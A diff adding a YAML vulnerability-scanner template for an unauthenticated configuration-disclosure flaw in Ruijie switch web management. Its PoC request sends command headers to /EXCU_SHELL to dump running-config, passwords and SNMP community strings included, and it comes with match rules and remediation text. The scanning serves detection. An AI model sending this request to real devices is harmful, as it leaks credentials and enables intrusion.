@@ -1,0 +1,85 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0523
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /EXCU_SHELL
+    Headers: |-
+      Cmdnum: 1
+      Command1: show running-config
+      Confirm1: n
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 携带 EXCU_SHELL 命令头请求配置导出接口，验证是否未鉴权返回 running-config
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: status
+    ResponseIndex: -1
+    Target: body
+    Condition: equals
+    Content: "200"
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      running-config
+      Building configuration
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-306
+CvssScore: "8.2"
+Fingerprint: Ruijie
+Tech:
+  - ruijie
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 锐捷交换机 WEB管理系统 EXCU_SHELL 配置泄露
+    Description: |-
+      锐捷交换机 WEB 管理系统的 /EXCU_SHELL 接口未鉴权：携带 Cmdnum/Command1 请求头即可执行
+      show running-config，未认证即可导出设备完整配置（含口令、SNMP 团体字、接口配置）。
+      （**配置特征判定**）：响应命中 running-config/Building configuration（思科系配置导出特征）
+      即判定。已知边界：设备固件差异可能使输出为空（漏报）；响应为分段输出时特征仍在 body。
+    Solution: 升级锐捷设备固件到官方修复版本；EXCU_SHELL 接口增加鉴权或下线；命中后立即更换设备口令与 SNMP 团体字。
+    AffectedProducts: 锐捷交换机 WEB 管理系统（RG-SW 系列）
+  en:
+    Name: Ruijie switch WEB EXCU_SHELL Configuration Disclosure
+    Description: |-
+      The /EXCU_SHELL endpoint of the Ruijie switch WEB management system is unauthenticated: with
+      Cmdnum/Command1 headers it executes show running-config, exporting the full device configuration
+      (passwords, SNMP communities, interface config) without authentication.
+      Judgment basis (**configuration signature judgment**): running-config / Building configuration (Cisco-style
+      export signatures) in the response confirms it.
+      Known limitations: firmware differences may yield empty output (miss); segmented output still carries the
+      signature in the body.
+    Solution: Upgrade Ruijie device firmware to the official fixed version; authenticate or retire EXCU_SHELL; rotate device passwords and SNMP communities after a hit.
+    AffectedProducts: Ruijie switch WEB management system (RG-SW series)
+PocType: yaml
+AddTime: 2026-09-28T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
